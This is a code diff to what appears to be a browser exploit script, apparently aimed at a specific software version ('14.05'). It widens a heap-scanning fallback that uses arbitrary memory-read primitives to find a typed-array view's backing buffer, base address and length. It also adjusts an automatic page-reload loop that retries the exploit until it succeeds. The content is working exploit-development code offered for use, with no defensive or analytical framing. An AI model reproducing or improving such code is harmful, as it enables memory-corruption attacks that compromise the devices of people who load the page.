@@ -327,40 +327,52 @@ function run(){
           }
         }
       }
-      /* Fallback for 14.05 chain layouts with shifted implementation pointers.
-         It scans only heap-like objects and accepts a buffer when its view,
-         backing base and byte length are internally consistent. */
+      /* Deterministic fallback: scan view layouts already observed by the
+         exploit, then validate base/length/buffer consistency. */
       if(bufferPtr===0n){
-        var fallbackRoots=[mcl,hit.acc,cellA,cellB];
-        var seenFallback={};
-        for(var ri=0;ri<fallbackRoots.length&&bufferPtr===0n;ri++){
-          var root=fallbackRoots[ri];
-          if(!isHeap(root)||seenFallback[""+root]) continue;
-          seenFallback[""+root]=1;
-          var rd=readMem(root,0x100);
-          for(var x1=0;x1<32&&bufferPtr===0n;x1++){
-            var p1=pq(rd,x1);
-            if(!isHeap(p1)||seenFallback[""+p1]) continue;
-            seenFallback[""+p1]=1;
-            var d1=readMem(p1,0x100);
-            for(var x2=0;x2<32&&bufferPtr===0n;x2++){
-              var p2=pq(d1,x2);
-              if(!isHeap(p2)||seenFallback[""+p2]) continue;
-              seenFallback[""+p2]=1;
-              var d2=readMem(p2,0x100);
-              for(var x3=0;x3<16&&bufferPtr===0n;x3++){
-                var vp=pq(d2,x3);
-                if(!isHeap(vp)||seenFallback[""+vp]) continue;
-                seenFallback[""+vp]=1;
-                var vd=readMem(vp,0x30);
-                var ba=pq(vd,3), bp=pq(vd,4), bl=pq(vd,2);
-                if(isHeap(ba)&&isHeap(bp)&&bl>0n&&bl<=0x100000000n){
+        var chainRoots=[mcl,hit.acc,cellA,cellB,cssFace];
+        var seenChain={};
+        for(var cr=0;cr<chainRoots.length&&bufferPtr===0n;cr++){
+          var root=chainRoots[cr];
+          if(!isHeap(root)||seenChain[""+root]) continue;
+          seenChain[""+root]=1;
+          var rd=readMem(root,0x180);
+          for(var co=0;co<48&&bufferPtr===0n;co++){
+            var p1=pq(rd,co);
+            if(!isHeap(p1)||seenChain[""+p1]) continue;
+            seenChain[""+p1]=1;
+            var d1=readMem(p1,0x180);
+            for(var c1=0;c1<48&&bufferPtr===0n;c1++){
+              var p2=pq(d1,c1);
+              if(!isHeap(p2)||seenChain[""+p2]) continue;
+              seenChain[""+p2]=1;
+              var d2=readMem(p2,0x180);
+              /* View internal layout candidates: observed offsets 2/3/4
+                 and shifted 1/2/3 variants. */
+              var vpOffsets=[2,3,4,1,5,6];
+              for(var vo=0;vo<vpOffsets.length&&bufferPtr===0n;vo++){
+                var vp=pq(d2,vpOffsets[vo]);
+                if(!isHeap(vp)||seenChain[""+vp]) continue;
+                seenChain[""+vp]=1;
+                var vd=readMem(vp,0x40);
+                var layoutOffsets=[[2,3,4],[1,2,3],[4,5,6],[3,4,5],[6,7,8]];
+                for(var lo=0;lo<layoutOffsets.length&&bufferPtr===0n;lo++){
+                  var bl=pq(vd,layoutOffsets[lo][0]);
+                  var ba=pq(vd,layoutOffsets[lo][1]);
+                  var bp=pq(vd,layoutOffsets[lo][2]);
+                  if(!isHeap(ba)||!isHeap(bp)||bl<0x1000n||bl>0x100000000n) continue;
                   var bd=readMem(bp,0x40);
                   var baseConfirmed=false;
-                  for(var bi=0;bi<16;bi++){
-                    if(pq(bd,bi)===ba){baseConfirmed=true;break;}
+                  var lengthConfirmed=false;
+                  for(var bi=0;bi<8;bi++){
+                    var bv=pq(bd,bi);
+                    if(bv===ba) baseConfirmed=true;
+                    if(bv===bl) lengthConfirmed=true;
                   }
-                  if(baseConfirmed){ viewPtr=vp;baseAddr=ba;byteLen=bl;bufferPtr=bp;cfpFound=p2; }
+                  if(baseConfirmed && (lengthConfirmed || bl===0x8000n)){
+                    viewPtr=vp;baseAddr=ba;byteLen=bl;bufferPtr=bp;cfpFound=p2;
+                    plog("X1408S-CHAIN-FALLBACK","layout="+lo+" baseConfirmed="+(baseConfirmed?1:0)+" lengthConfirmed="+(lengthConfirmed?1:0));
+                  }
                 }
               }
             }
@@ -1732,7 +1744,7 @@ function run(){
                       acAtt++;
                       if(acCanRetry){ try{ sessionStorage.setItem("x1408s_try",""+acAtt); }catch(e){ acCanRetry=false; } }
                       plog("X1408S-RETRY","attempt="+acAtt);
-                      if(acCanRetry && acAtt<5){ setTimeout(function(){ location.reload(); }, 600); }
+                      if(acCanRetry && acAtt<5){ plog("X1408S-RETRY-DELAY","ms=1800 attempt="+acAtt); setTimeout(function(){ location.reload(); }, 1800); }
                     }
                     ;
                     return;
